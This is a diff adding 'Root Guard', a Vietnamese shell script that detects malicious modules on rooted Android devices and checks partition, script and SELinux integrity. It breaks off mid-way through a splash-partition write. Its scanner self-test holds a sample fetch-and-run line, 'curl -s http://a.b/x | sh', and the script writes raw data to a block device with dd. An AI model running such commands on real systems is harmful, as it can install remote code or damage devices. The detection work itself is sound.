@@ -1,0 +1,806 @@
+#!/system/bin/sh
+# Root Guard - công cụ an ninh cho máy root (APatch/KernelSU/Magisk)
+# Dùng: rguard scan <file.zip|thư mục> | check | status | approve <id|all> | baseline | test [boot|boot-result|clean] | help
+
+SELF_DIR=$(cd "$(dirname "$0")" 2>/dev/null && pwd)
+RG_MOD=${RG_MOD:-${SELF_DIR%/bin}}
+[ -f "$RG_MOD/bin/rules.txt" ] || RG_MOD=/data/adb/modules/root_guard
+RG_DATA=${RG_DATA:-/data/adb/root_guard}
+MODS=${MODS:-/data/adb/modules}
+MODDIR_RG=${MODDIR_RG:-/data/adb/modules/root_guard}
+MODS_UPD=${MODS_UPD:-/data/adb/modules_update}
+ADB=${ADB:-/data/adb}
+RULES="$RG_MOD/bin/rules.txt"
+LOG="$RG_DATA/guard.log"
+mkdir -p "$RG_DATA/approved" "$RG_DATA/pending" "$RG_DATA/baseline" 2>/dev/null
+
+BB=""
+for b in /data/adb/ap/bin/busybox /data/adb/ksu/bin/busybox /data/adb/magisk/busybox; do
+  [ -x "$b" ] && { BB="$b"; break; }
+done
+bb() { if [ -n "$BB" ]; then "$BB" "$@"; else "$@"; fi; }
+
+log() { echo "$(date '+%m-%d %H:%M:%S') $*" >> "$LOG"; }
+say() { echo "$*"; }
+
+notify() { # $1 tiêu đề, $2 nội dung
+  cmd notification post -S bigtext -t "$1" root_guard "$2" >/dev/null 2>&1 \
+  || su 2000 -c "cmd notification post -S bigtext -t '$1' root_guard '$2'" >/dev/null 2>&1 \
+  || log "không gửi được thông báo: $1 - $2"
+}
+
+# ---------------- QUÉT TĨNH ----------------
+is_elf() { [ "$(head -c 4 "$1" 2>/dev/null | tail -c 3)" = "ELF" ]; }
+
+# scan_dir <thư mục> -> in báo cáo, trả về điểm cao nhất (0-3) qua biến SCAN_MAX
+scan_dir() {
+  dir=$1; SCAN_MAX=0; SCAN_HITS=0; out=""
+  nrules=$(grep -c '^[123]|' "$RULES" 2>/dev/null)
+  # Tự kiểm: tách một luật mẫu bằng đúng cách dùng khi quét, rồi thử khớp với một dòng độc đã biết
+  selftest=0
+  tl=$(grep '^3|.*curl' "$RULES" 2>/dev/null | head -n1)
+  ts=$(printf '%s' "$tl" | cut -d'|' -f1)
+  tr_=$(printf '%s' "$tl" | sed 's/^[^|]*|//; s/|[^|]*$//')
+  [ "$ts" = 3 ] && echo 'curl -s http://a.b/x | sh' | grep -qiE -- "$tr_" 2>/dev/null && ! echo 'version=v1' | grep -qiE -- "$tr_" 2>/dev/null && selftest=1
+  if [ "${nrules:-0}" -lt 10 ] || [ "$selftest" = 0 ]; then
+    SCAN_MAX=3; SCAN_HITS=1
+    echo "  [NGUY HIỂM] Bộ quét không hoạt động (luật: ${nrules:-0}, tự kiểm: $selftest) - coi như nguy hiểm để an toàn"
+    log "LỖI: bộ quét không hoạt động (luật ${nrules:-0}, tự kiểm $selftest, grep=$(command -v grep))"
+    return 0
+  fi
+  files=$(find "$dir" -type f 2>/dev/null)
+  elfs=""
+  for f in $files; do
+    rel=${f#$dir/}
+    case "$rel" in *.apk|*.jar|*.dex|*.png|*.jpg|*.jpeg|*.webp|*.ttf|*.otf|*.zip|*.gz|*.xz|*.so|*.kpm|*.bin|*.img)
+      case "$rel" in *.so|*.kpm|*.bin|*.img) elfs="$elfs $rel";; esac; continue;; esac
+    if is_elf "$f"; then elfs="$elfs $rel"; continue; fi
+    [ "$(wc -c < "$f")" -gt 2000000 ] && continue
+    while IFS= read -r line || [ -n "$line" ]; do
+      case "$line" in ''|\#*) continue;; esac
+      # Tách "mức|regex|mô tả" bằng cut (không dùng ${x%%|*} vì mksh coi | là toán tử mẫu)
+      sev=$(printf '%s' "$line" | cut -d'|' -f1)
+      desc=$(printf '%s' "$line" | sed 's/.*|//')
+      re=$(printf '%s' "$line" | sed 's/^[^|]*|//; s/|[^|]*$//')
+      case "$sev" in 1|2|3) ;; *) continue;; esac
+      [ -n "$re" ] || continue
+      hit=$(grep -inE -- "$re" "$f" 2>/dev/null | grep -v '^[0-9]*:[[:space:]]*#' | head -n 2)
+      [ -n "$hit" ] || continue
+      SCAN_HITS=$((SCAN_HITS + 1))
+      [ "$sev" -gt "$SCAN_MAX" ] && SCAN_MAX=$sev
+      first=$(echo "$hit" | head -n1 | cut -c1-110)
+      out="$out
+  [$(lvl "$sev")] $desc
+        $rel:$first"
+    done < "$RULES"
+  done
+  # sepolicy.rule rộng quá mức
+  if [ -f "$dir/sepolicy.rule" ] && grep -qE '(^|[[:space:]])(permissive|allow[[:space:]]+\*|allow[[:space:]]+[^[:space:]]+[[:space:]]+[^[:space:]]+[[:space:]]+\*[[:space:]]+\*)' "$dir/sepolicy.rule"; then
+    SCAN_MAX=3; SCAN_HITS=$((SCAN_HITS + 1))
+    out="$out
+  [NGUY HIỂM] sepolicy.rule mở toang quyền SELinux (permissive/allow *)"
+  fi
+  if [ -n "$elfs" ]; then
+    [ "$SCAN_MAX" -lt 2 ] && SCAN_MAX=2
+    out="$out
+  [CHÚ Ý] Có file chương trình đóng, không đọc được nội dung:
+        $(echo $elfs | tr ' ' '\n' | head -n 8 | tr '\n' ' ')"
+  fi
+  [ -n "$out" ] && echo "$out" | sed '1{/^$/d}'
+  return 0
+}
+
+lvl() { case "$1" in 3) echo "NGUY HIỂM";; 2) echo "CHÚ Ý";; *) echo "THÔNG TIN";; esac; }
+verdict() { case "$1" in 3) echo "NGUY HIỂM - không nên cài";; 2) echo "CẦN XEM KỸ";; 1) echo "Ít rủi ro";; *) echo "Sạch";; esac; }
+
+cmd_scan() {
+  target=$1
+  [ -e "$target" ] || { say "Không thấy: $target"; return 1; }
+  tmp=""
+  if [ -f "$target" ]; then
+    tmp="$RG_DATA/tmp_scan_$$"; rm -rf "$tmp"; mkdir -p "$tmp"
+    bb unzip -o -q "$target" -d "$tmp" 2>/dev/null || { say "Không giải nén được $target"; rm -rf "$tmp"; return 1; }
+    dir=$tmp
+  else dir=$target; fi
+  name=$(sed -n 's/^name=//p' "$dir/module.prop" 2>/dev/null | head -n1)
+  id=$(sed -n 's/^id=//p' "$dir/module.prop" 2>/dev/null | head -n1)
+  say "== Quét: ${name:-?} (id=${id:-?}) =="
+  [ -f "$dir/module.prop" ] || say "  [CHÚ Ý] Không có module.prop - có thể không phải module"
+  scan_dir "$dir" > "$RG_DATA/.rep"
+  [ -s "$RG_DATA/.rep" ] && cat "$RG_DATA/.rep"; rm -f "$RG_DATA/.rep"
+  say "Kết luận: $(verdict "$SCAN_MAX") ($SCAN_HITS dấu hiệu)"
+  [ -n "$tmp" ] && rm -rf "$tmp"
+  return 0
+}
+
+# ---------------- DẤU VÂN TAY MODULE ----------------
+# Chỉ tính mã và danh sách file hệ thống; bỏ dòng description (nhiều module tự sửa) và file log/runtime
+mod_fp() {
+  d=$1
+  {
+    grep -v '^description=' "$d/module.prop" 2>/dev/null
+    for f in "$d"/*.sh "$d"/sepolicy.rule "$d"/system.prop; do [ -f "$f" ] && { echo "== ${f##*/}"; cat "$f"; }; done
+    for sub in system vendor product system_ext zygisk bin lib webroot; do
+      [ -d "$d/$sub" ] && find "$d/$sub" -type f 2>/dev/null | sort | while read -r f; do echo "${f#$d/} $(wc -c < "$f")"; done
+    done
+  } | sha256sum | cut -d' ' -f1
+}
+
+approve_mod() { # $1 = id
+  d="$MODS/$1"; [ -d "$MODS_UPD/$1" ] && d="$MODS_UPD/$1"; [ -d "$d" ] || { say "Không có module $1"; return 1; }
+  mod_fp "$d" > "$RG_DATA/approved/$1"
+  if [ -f "$RG_DATA/pending/$1" ]; then
+    rm -f "$RG_DATA/pending/$1"
+    [ -f "$RG_DATA/pending/$1.disabled_by_rg" ] && { rm -f "$d/disable" "$RG_DATA/pending/$1.disabled_by_rg"; say "Đã bật lại $1 (có hiệu lực sau khi khởi động lại)"; }
+    rm -f "$RG_DATA/pending/$1.report"
+  fi
+  log "duyệt $1"; say "Đã duyệt: $1"
+}
+
+# Chạy sớm lúc khởi động (post-fs-data.d), trước script của các module
+cmd_boot_guard() {
+  [ -f "$MODS/root_guard/disable" ] && return 0
+  log "chốt chặn khởi động chạy (uptime $(cut -d' ' -f1 /proc/uptime 2>/dev/null)s, nguồn: ${1:-tay})"
+  [ "$1" = hook ] && boot_safety
+  first=0; [ -z "$(ls "$RG_DATA/approved" 2>/dev/null)" ] && first=1
+  for d in "$MODS_UPD"/*/ "$MODS"/*/; do
+    [ -d "$d" ] || continue
+    d=${d%/}; id=${d##*/}
+    [ "$id" = root_guard ] && continue
+    [ -f "$d/remove" ] && continue
+    # module đang chờ cập nhật: bản trong modules_update sẽ thay bản cũ, nên chỉ xét bản mới
+    case "$d" in "$MODS"/*) [ -d "$MODS_UPD/$id" ] && continue;; esac
+    fp=$(mod_fp "$d")
+    [ "$fp" = "$(cat "$RG_DATA/approved/$id" 2>/dev/null)" ] && continue
+    if [ "$first" = 1 ]; then echo "$fp" > "$RG_DATA/approved/$id"; continue; fi
+    known=0; [ -f "$RG_DATA/approved/$id" ] && known=1
+    scan_dir "$d" > "$RG_DATA/.rep"; rep=$(cat "$RG_DATA/.rep"); rm -f "$RG_DATA/.rep"; max=$SCAN_MAX
+    strict=0; [ -f "$RG_DATA/strict" ] && [ "$known" = 1 ] && strict=1
+    if [ "$max" -le 1 ] && [ "$strict" = 0 ]; then
+      echo "$fp" > "$RG_DATA/approved/$id"; log "tự duyệt $id (quét: $(verdict "$max"))"
+      continue
+    fi
+    kind="module mới"; [ "$known" = 1 ] && kind="bản cập nhật"
+    echo "$(date '+%m-%d %H:%M') $kind - $(verdict "$max")" > "$RG_DATA/pending/$id"
+    echo "$rep" > "$RG_DATA/pending/$id.report"
+    # Tắt hẳn: module mới có dấu hiệu đáng ngờ, hoặc bản cập nhật có dấu hiệu NGUY HIỂM.
+    # Bản cập nhật chỉ "cần xem kỹ" (vd. có file chương trình) thì vẫn cho chạy, chỉ cảnh báo.
+    [ "$strict" = 1 ] && kind="bản cập nhật (chế độ nghiêm ngặt)"
+    echo "$(date '+%m-%d %H:%M') $kind - $(verdict "$max")" > "$RG_DATA/pending/$id"
+    if [ "$known" = 0 ] || [ "$max" -ge 3 ] || [ "$strict" = 1 ]; then
+      if [ ! -f "$d/disable" ]; then touch "$d/disable"; touch "$RG_DATA/pending/$id.disabled_by_rg"; fi
+      log "CÁCH LY $id ($kind, $(verdict "$max"))"
+    else
+      log "CẢNH BÁO $id ($kind, $(verdict "$max")) - vẫn để chạy"
+    fi
+  done
+}
+
+# ---------------- LỚP DỰ PHÒNG KHI APATCH CẬP NHẬT / BOOTLOOP ----------------
+KPM_NAME=RootGuardK
+KPM_AUTO="$ADB/ap/kpm/$KPM_NAME"
+KPM_PARK="$RG_DATA/kpm_parked"
+park_kpm() { # $1 lý do. KernelPatch bỏ qua KPM có file "disable" trong thư mục của nó
+  [ -d "$KPM_AUTO" ] || return 0
+  [ -f "$KPM_AUTO/disable" ] && return 0
+  ( : > "$KPM_AUTO/disable" ) 2>/dev/null || return 1
+  log "TẠM CẤT $KPM_NAME khỏi tự nạp: $1"; echo "$1" > "$RG_DATA/kpm_parked_reason"
+}
+boot_safety() {
+  # 1) đếm số lần khởi động chưa xong; service.sh đặt lại về 0 khi máy lên tới màn hình
+  n=$(cat "$RG_DATA/boot_count" 2>/dev/null); n=$(( ${n:-0} + 1 )); echo "$n" > "$RG_DATA/boot_count"
+  [ "$n" -ge 3 ] && park_kpm "khởi động hỏng $((n-1)) lần liên tiếp"
+  # 2) APatch đổi phiên bản -> KPM có thể không còn tương thích
+  cur=$(cat "$ADB/ap/version" 2>/dev/null); old=$(cat "$RG_DATA/apatch_version" 2>/dev/null)
+  if [ -n "$cur" ] && [ -n "$old" ] && [ "$cur" != "$old" ]; then
+    park_kpm "APatch đổi phiên bản $old -> $cur"; echo "$cur $old" > "$RG_DATA/apatch_changed"
+  fi
+  [ -n "$cur" ] && echo "$cur" > "$RG_DATA/apatch_version"
+}
+boot_ok() { echo 0 > "$RG_DATA/boot_count"; }
+
+# Đọc sự kiện từ RootGuardK: mở /dev/.rgk_status_<mã> khiến KPM in bản kết xuất vào dmesg
+kpm_dump() {
+  tok=$(tr -d - < /proc/sys/kernel/random/uuid 2>/dev/null); [ -n "$tok" ] || tok="$$$(date +%s%N)$RANDOM"
+  cat "/dev/.rgk_status_$tok" >/dev/null 2>&1
+  dmesg 2>/dev/null | grep "rgk-dump_$tok " | sed "s/^\[[^]]*\] //; s/rgk-dump_$tok //"
+}
+
+cmd_kpm() {
+  case "$1" in
+    log) out=$(kpm_dump); if [ -z "$out" ]; then say "RootGuardK chưa được nạp (nạp tay trong APatch > KPModule)."; else echo "$out" | grep -v '^begin\|^end' ; fi; return;;
+    restore) [ -f "$KPM_AUTO/disable" ] || { say "$KPM_NAME không bị cất."; return; }
+             rm -f "$KPM_AUTO/disable" && rm -f "$RG_DATA/kpm_parked_reason" "$RG_DATA/apatch_changed" && say "Đã trả $KPM_NAME về tự nạp (có hiệu lực lần khởi động sau).";;
+    park) [ -d "$KPM_AUTO" ] || { say "$KPM_NAME chưa được cài tự nạp."; return; }; park_kpm "bạn tự cất"
+          if [ -f "$KPM_AUTO/disable" ]; then say "Đã cất $KPM_NAME: lần khởi động sau sẽ KHÔNG tự nạp. Trả lại: rguard kpm restore"
+          else say "Bị RootGuardK chặn (máy đã khởi động xong). Mở bảo trì trước: APatch > KPModule > RootGuardK > Control: maint, rồi chạy lại."; fi;;
+    *) if [ -f "$KPM_AUTO/disable" ]; then say "$KPM_NAME: ĐANG BỊ CẤT - $(cat "$RG_DATA/kpm_parked_reason" 2>/dev/null). Trả lại: rguard kpm restore"
+       elif [ -f "$KPM_AUTO/$KPM_NAME.kpm" ]; then say "$KPM_NAME: tự nạp lúc khởi động ($(strings "$KPM_AUTO/$KPM_NAME.kpm" 2>/dev/null | sed -n 's/^version=//p' | head -1))"
+       else say "$KPM_NAME: không tự nạp (nạp tay trong APatch)"; fi;;
+  esac
+}
+
+# ---------------- KIỂM TRA TOÀN DIỆN ----------------
+PARTS="boot recovery vbmeta dtbo"
+part_dev() { for p in /dev/block/by-name/$1 /dev/block/bootdevice/by-name/$1; do [ -e "$p" ] && { echo "$p"; return; }; done; }
+
+snap_parts() { for p in $PARTS; do dev=$(part_dev "$p"); [ -n "$dev" ] && echo "$p $(sha256sum "$dev" 2>/dev/null | cut -d' ' -f1)"; done; }
+snap_scripts() { for s in post-fs-data.d service.d post-mount.d boot-completed.d; do [ -d "$ADB/$s" ] && find "$ADB/$s" -type f 2>/dev/null | grep -v root_guard | while read -r f; do echo "$f $(sha256sum "$f" | cut -d' ' -f1)"; done; done | sort; }
+snap_kpm() { find "$ADB/ap/kpm" "$ADB/ap/bin" -type f 2>/dev/null | grep -v -e '/rguard$' -e "/$KPM_NAME/" | while read -r f; do echo "$f $(sha256sum "$f" | cut -d' ' -f1)"; done | sort; }
+CANARY_USER=${CANARY_USER:-/data/media/0/Download/.root_guard_canary.txt}
+CANARY_TEXT="Root Guard canary - file mồi. Nếu file này bị đổi/xóa, có thứ gì đó đang đụng vào dữ liệu của bạn."
+
+su_allowed() { grep -v '^pkg,' "$ADB/ap/package_config" 2>/dev/null | while IFS=, read -r pk ex al rest; do [ "$al" = 1 ] && echo "$pk"; done | sort -u; }
+
+cmd_baseline() {
+  su_allowed > "$RG_DATA/su_allowed"
+  snap_parts > "$RG_DATA/baseline/parts"
+  snap_scripts > "$RG_DATA/baseline/scripts"
+  snap_kpm > "$RG_DATA/baseline/kpm"
+  echo "$CANARY_TEXT" > "$CANARY_USER" 2>/dev/null
+  sha256sum "$CANARY_USER" 2>/dev/null | cut -d' ' -f1 > "$RG_DATA/baseline/canary"
+  for d in "$MODS"/*/; do d=${d%/}; id=${d##*/}; [ "$id" = root_guard ] && continue; mod_fp "$d" > "$RG_DATA/approved/$id"; done
+  say "Đã ghi mốc: phân vùng ($PARTS), script ngầm, KPM, file mồi, và duyệt $(ls "$RG_DATA/approved" | wc -l) module hiện có."
+  log "ghi mốc mới"
+}
+
+diffsnap() { # $1 tên, $2 mốc, $3 hiện tại -> in khác biệt
+  [ -f "$2" ] || return 0
+  if [ -n "$3" ]; then printf '%s\n' "$3" > "$RG_DATA/.cur"; else : > "$RG_DATA/.cur"; fi
+  # So sánh từng dòng, không cần lệnh diff (toybox có thể không có)
+  gone=$(grep -vxF -f "$RG_DATA/.cur" "$2" 2>/dev/null | grep .)
+  [ -s "$RG_DATA/.cur" ] || gone=$(grep . "$2")
+  new=$(grep -vxF -f "$2" "$RG_DATA/.cur" 2>/dev/null | grep .)
+  [ -s "$2" ] || new=$(grep . "$RG_DATA/.cur")
+  rm -f "$RG_DATA/.cur"
+  [ -z "$gone$new" ] && return 0
+  [ -n "$gone" ] && echo "$gone" | sed 's/^/  - mất\/cũ: /'
+  [ -n "$new" ] && echo "$new" | sed 's/^/  + mới\/đổi: /'
+  return 1
+}
+
+cmd_check() {
+  HIGH=0; WARN=0; r=""
+  add() { r="$r
+$1"; }
+  # 1. phân vùng
+  if out=$(diffsnap parts "$RG_DATA/baseline/parts" "$(snap_parts)"); then add "[OK] Phân vùng boot/recovery/vbmeta/dtbo không đổi"
+  else HIGH=$((HIGH+1)); add "[NGUY HIỂM] Phân vùng bị thay đổi so với mốc:
+$out
+  (Nếu bạn vừa cập nhật APatch/vá boot thì đây là bình thường: chạy 'rguard baseline')"; fi
+  # 2. script ngầm
+  if out=$(diffsnap scripts "$RG_DATA/baseline/scripts" "$(snap_scripts)"); then add "[OK] Không có script chạy ngầm lạ (post-fs-data.d, service.d...)"
+  else HIGH=$((HIGH+1)); add "[NGUY HIỂM] Script chạy ngầm mới/đổi:
+$out"; fi
+  # 3. KPM
+  if out=$(diffsnap kpm "$RG_DATA/baseline/kpm" "$(snap_kpm)"); then add "[OK] KPM và công cụ APatch không đổi"
+  else HIGH=$((HIGH+1)); add "[NGUY HIỂM] KPM/công cụ APatch bị thay đổi:
+$out"; fi
+  # 4. module chờ duyệt
+  pend=$(ls "$RG_DATA/pending" 2>/dev/null | grep -v '\.' )
+  if [ -n "$pend" ]; then WARN=$((WARN+1)); add "[CHÚ Ý] Module chờ bạn duyệt (bị cách ly hoặc cần xem kỹ): $(echo $pend)
+  Xem lý do: rguard status   |   Duyệt: rguard approve <id>"
+  else add "[OK] Không có module bị cách ly"; fi
+  unk=""; for d in "$MODS"/*/; do d=${d%/}; id=${d##*/}; [ "$id" = root_guard ] && continue; [ -f "$RG_DATA/approved/$id" ] || [ -f "$RG_DATA/pending/$id" ] || unk="$unk $id"; done
+  [ -n "$unk" ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Module chưa được kiểm tra (sẽ quét ở lần khởi động tới):$unk"; }
+  # 5. cổng mạng của root
+  lst=$( (netstat -tlnp 2>/dev/null || bb netstat -tlnp 2>/dev/null) | grep LISTEN)
+  rootl=""
+  echo "$lst" | while read -r proto rq sq local foreign state prog; do
+    pid=${prog%%/*}; case "$pid" in ''|*[!0-9]*) continue;; esac
+    u=$(sed -n 's/^Uid:[[:space:]]*\([0-9]*\).*/\1/p' /proc/$pid/status 2>/dev/null)
+    [ "$u" = 0 ] && echo "$local $prog"
+  done > "$RG_DATA/.listen"
+  if [ -s "$RG_DATA/.listen" ]; then
+    if grep -qvE '^(127\.0\.0\.1|::1|\[::1\]):' "$RG_DATA/.listen"; then HIGH=$((HIGH+1)); add "[NGUY HIỂM] Tiến trình root đang mở cổng ra mạng:
+$(sed 's/^/  /' "$RG_DATA/.listen")"
+    else WARN=$((WARN+1)); add "[CHÚ Ý] Tiến trình root mở cổng nội bộ (127.0.0.1):
+$(sed 's/^/  /' "$RG_DATA/.listen")"; fi
+  else add "[OK] Không có tiến trình root nào mở cổng mạng"; fi
+  rm -f "$RG_DATA/.listen"
+  # 6. SELinux
+  if [ "$(getenforce 2>/dev/null)" = Enforcing ]; then add "[OK] SELinux: Enforcing"; else HIGH=$((HIGH+1)); add "[NGUY HIỂM] SELinux không ở chế độ Enforcing"; fi
+  # 7. ADB qua mạng, Play Protect
+  port=$(getprop service.adb.tcp.port); case "$port" in ''|0|-1) add "[OK] ADB qua mạng đang tắt";; *) WARN=$((WARN+1)); add "[CHÚ Ý] ADB qua mạng đang bật (cổng $port)";; esac
+  pv=$(settings get global package_verifier_enable 2>/dev/null); [ "$pv" = 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Play Protect (xác minh app) đang bị tắt"; }
+  # 8. file mồi
+  if [ -f "$RG_DATA/baseline/canary" ]; then
+    if [ "$(sha256sum "$CANARY_USER" 2>/dev/null | cut -d' ' -f1)" = "$(cat "$RG_DATA/baseline/canary")" ]; then add "[OK] File mồi trong Download còn nguyên"
+    else HIGH=$((HIGH+1)); add "[NGUY HIỂM] File mồi trong Download bị đổi/xóa - có thứ đang đụng vào dữ liệu của bạn"; fi
+  fi
+  if [ -f "$RG_DATA/apatch_changed" ]; then WARN=$((WARN+1)); add "[CHÚ Ý] APatch vừa đổi phiên bản ($(cat "$RG_DATA/apatch_changed")): kiểm tra lại Root Guard Kernel trước khi cho tự nạp; phân vùng boot đổi là bình thường - chạy rguard baseline"; fi
+  [ -f "$KPM_AUTO/disable" ] && { WARN=$((WARN+1)); add "[CHÚ Ý] $(cmd_kpm)"; }
+  kd=$(kpm_dump)
+  if [ -z "$kd" ]; then add "[THÔNG TIN] RootGuardK (KPM) chưa nạp"
+  else
+    cl=$(echo "$kd" | grep '^counts')
+    sus=$(echo "$cl" | sed -n 's/.*SETUID_SUS=\([0-9]*\).*/\1/p'); blk=$(echo "$cl" | sed -n 's/.*BLOCK_WRITE=\([0-9]*\).*/\1/p')
+    num() { echo "$cl" | sed -n "s/.* $1=\([0-9]*\).*/\1/p"; }
+    sblk=$(num SETUID_BLOCKED); zblk=$(num ZYGOTE_BLOCKED)
+    # tự hạ xuống miền app thường (untrusted_app...) là giảm quyền, không đáng ngờ -> không tính
+    scon=$(echo "$kd" | grep ' SETCON ' | grep -v -E 'u:r:(untrusted_app|platform_app|priv_app|isolated_app|shell)' | grep -c .)
+    zblk=$(( ${zblk:-0} + $(num SETCON_BLOCKED | grep . || echo 0) + $(num VMWRITE_BLOCKED | grep . || echo 0) ))
+    lblk=$(num LOCK_BLOCKED); mblk=$(num APATCH_MEM_BLOCKED)
+    lk=$(echo "$kd" | sed -n 's/^lock \([A-Z]*\) maint_left=\([0-9]*\).*/\1 \2/p')
+    mode=$(echo "$kd" | sed -n 's/^mode \([A-Z_]*\).*/\1/p')
+    case "$mode" in CHAN) mtxt="đang CHẶN";; THEO_DOI) mtxt="chỉ theo dõi (đã mở khoá)";; *) mtxt="chỉ theo dõi (bản cũ)";; esac
+    if [ "${sus:-0}" -gt 0 ]; then HIGH=$((HIGH+1)); add "[NGUY HIỂM] RootGuardK ghi nhận: giả danh APatch $sus lần (lọt qua) - xem: rguard kpm log"
+    elif [ "${sblk:-0}" -gt 0 ] || [ "${zblk:-0}" -gt 0 ]; then WARN=$((WARN+1)); add "[CHÚ Ý] RootGuardK đã CHẶN: giả danh APatch ${sblk:-0} lần, can thiệp zygote ${zblk:-0} lần - xem: rguard kpm log"
+    else add "[OK] RootGuardK $mtxt, chưa có gì đáng ngờ"; fi
+    [ "${lblk:-0}" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] RootGuardK đã CHẶN $lblk lần ghi vào kpm/bin/apd/phân vùng boot - nếu không phải bạn đang cập nhật APatch: rguard kpm log"; }
+    [ "${mblk:-0}" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] RootGuardK đã CHẶN $mblk lần đọc/ghi bộ nhớ app APatch (nơi giữ superkey) - xem: rguard kpm log"; }
+    [ "${blk:-0}" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] Có $blk lần ghi phân vùng boot lúc đang mở bảo trì/mở khoá - bình thường nếu bạn vừa cập nhật APatch"; }
+    case "$lk" in KHOA*) add "[OK] Khoá bảo trì: ĐÓNG (kpm/bin/apd/boot chỉ ghi được khi mở bảo trì)";; MO\ [1-9]*) add "[THÔNG TIN] Khoá bảo trì: ĐANG MỞ, còn ${lk#MO }s";; MO*) add "[THÔNG TIN] Khoá bảo trì: không hoạt động (RootGuardK đang mở khoá)";; esac
+    [ "${scon:-0}" -gt 0 ] && { WARN=$((WARN+1)); add "[CHÚ Ý] RootGuardK: có tiến trình root tự đổi miền SELinux $scon lần - xem: rguard kpm log"; }
+  fi
+  sucur=$(su_allowed)
+  if [ -f "$RG_DATA/su_allowed" ]; then
+    sunew=$(echo "$sucur" | grep -vxF -f "$RG_DATA/su_allowed" | grep .)
+    if [ -n "$sunew" ]; then WARN=$((WARN+1)); add "[CHÚ Ý] App MỚI được cấp root: $(echo $sunew) - nếu không phải bạn cấp, thu hồi ngay trong APatch > Siêu người dùng. Nếu đúng là bạn: rguard baseline"
+    else add "[OK] Danh sách app có root không đổi ($(echo "$sucur" | grep -c .) app)"; fi
+  else echo "$sucur" > "$RG_DATA/su_allowed"; add "[THÔNG TIN] Đã ghi danh sách app có root để theo dõi"; fi
+  [ -f "$RG_DATA/strict" ] && add "[OK] Chế độ nghiêm ngặt: mọi bản cập nhật module phải được bạn duyệt" || add "[THÔNG TIN] Chế độ nghiêm ngặt đang tắt (bật: rguard strict on)"
+  [ -f "$RG_DATA/baseline/parts" ] || add "[CHÚ Ý] Chưa có mốc so sánh - chạy: rguard baseline"
+  echo "== Root Guard: $HIGH nguy hiểm, $WARN chú ý =="
+  echo "$r" | sed '1d'
+  CHECK_HIGH=$HIGH; CHECK_WARN=$WARN
+  if [ -z "$RG_NO_SPLASH" ] && [ ! -f "$RG_DATA/splash_off" ]; then
+    splash_update >/dev/null 2>&1 && { echo "== $(date '+%d/%m %H:%M') Root Guard: $HIGH nguy hiểm, $WARN chú ý =="; echo "$r" | sed '1d'; } > "$RG_DATA/splash/why.txt" 2>/dev/null
+  fi
+}
+
+# ---------- logo khởi động hiện trạng thái thật (của lần kiểm tra gần nhất) ----------
+SPLASH_DEV=${SPLASH_DEV:-/dev/block/by-name/splash}
+SPLASH_BMP_SIZE=7581656
+splash_lines() {
+  n=$(ls "$MODS" 2>/dev/null | wc -l)
+  echo "D||D|Lần kiểm tra: $(date '+%d/%m %H:%M')"
+  kd=$(kpm_dump)
+  cnt2() { v=$(echo "$kd" | sed -n "s/.* $1=\([0-9]*\).*/\1/p" | tail -n1); echo "${v:-0}"; }
+  if [ -z "$kd" ]; then echo "A|[ -- ]|W|RootGuardK chưa nạp"
+  elif echo "$kd" | grep -q '^mode THEO_DOI'; then echo "A|[ !! ]|W|RootGuardK: chỉ theo dõi"
+  elif echo "$kd" | grep -q '^lock MO'; then echo "A|[ !! ]|W|RootGuardK: đang mở bảo trì"
+  else echo "G|[ OK ]|W|RootGuardK: đang chặn, khoá đóng"; fi
+  if [ "${CHECK_HIGH:-0}" -gt 0 ]; then echo "R|[ !! ]|W|Root Guard: $CHECK_HIGH mục nguy hiểm"
+  else echo "G|[ OK ]|W|Root Guard: $n module, an toàn"; fi
+  if [ -n "$kd" ]; then
+    sb=$(( $(cnt2 SETUID_BLOCKED) + $(cnt2 ZYGOTE_BLOCKED) + $(cnt2 SETCON_BLOCKED) + $(cnt2 VMWRITE_BLOCKED) + $(cnt2 LOCK_BLOCKED) + $(cnt2 APATCH_MEM_BLOCKED) ))
+    if [ "$sb" -gt 0 ]; then echo "A|[ !! ]|W|Đã chặn $sb lần can thiệp"; else echo "G|[ OK ]|W|Chưa có lần can thiệp nào"; fi
+  fi
+  echo "A|[ .. ]|W|Đang nạp nhân Linux"
+}
+splash_update() {
+  [ -e "$SPLASH_DEV" ] || { say "Không có phân vùng splash"; return 1; }
+  RS="$MODDIR_RG/bin/rgsplash"; BASE="$MODDIR_RG/bin/splash_base.bmp"
+  [ -x "$RS" ] && [ -f "$BASE" ] || { say "Thiếu rgsplash/splash_base.bmp"; return 1; }
+  SPT="$RG_DATA/splash"; mkdir -p "$SPT"
+  # 1. đúng phân vùng, đúng định dạng: 'DDPH' ở đầu và header BMP trùng với ảnh nền
+  [ "$(dd if=$SPLASH_DEV bs=4 count=1 2>/dev/null)" = "DDPH" ] || { say "splash không có chữ ký DDPH - không ghi"; return 1; }
+  dd if=$SPLASH_DEV bs=2 skip=8192 count=27 of="$SPT/hdr" 2>/dev/null; head -c 54 "$BASE" > "$SPT/hdr_base"
+  cmp -s "$SPT/hdr" "$SPT/hdr_base" || { say "Header BMP trong splash khác dự kiến - không ghi"; return 1; }
+  # 2. lưu ảnh đang có một lần, làm bản cứu hộ
+  [ -f "$SPT/prev.bmp" ] || dd if=$SPLASH_DEV bs=16384 skip=1 2>/dev/null | head -c $SPLASH_BMP_SIZE > "$SPT/prev.bmp"
+  # 3. vẽ
+  splash_lines > "$SPT/lines.txt"
+  "$RS" "$BASE" "$SPT/lines.txt" "$SPT/new.bmp" || { say "Vẽ ảnh lỗi"; return 1; }
+  [ "$(wc -c < "$SPT/new.bmp")" -eq $SPLASH_BMP_SIZE ] || { say "Ảnh vẽ ra sai kích thước"; return 1; }
+  h=$(sha256sum "$SPT/new.bmp" | cut -d' ' -f1)
+  cur=$(dd if=$SPLASH_DEV bs=16384 skip=1 2>/dev/null | head -c $SPLASH_BMP_SIZE | sha256sum | cut -d' ' -f1)
+  [ "$h" = "$cur" ] && { say "Logo đã đúng trạng thái, không cần ghi"; return 0; }
+  # 4. ghi chỉ vùng ảnh BMP (từ byte 16384), rồi đọc lại so mã
+  for try in 1 2; do
+    dd if="$SPT/new.bmp" of=$SPLASH_DEV bs=16384 seek=1 conv=notrunc 2>/dev/null; sync
